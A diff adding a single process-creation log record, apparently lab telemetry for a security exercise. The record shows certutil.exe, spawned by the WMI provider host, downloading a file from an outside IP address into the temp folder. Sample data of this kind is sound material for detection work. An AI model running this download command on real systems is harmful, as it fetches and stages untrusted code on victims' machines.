@@ -1,0 +1,1 @@
+{"UtcTime": "2026-11-17T09:13:00Z", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "CommandLine": "certutil.exe -urlcache -f http://198.51.100.23/x %TEMP%\\x", "User": "NT230LAB\\student"}
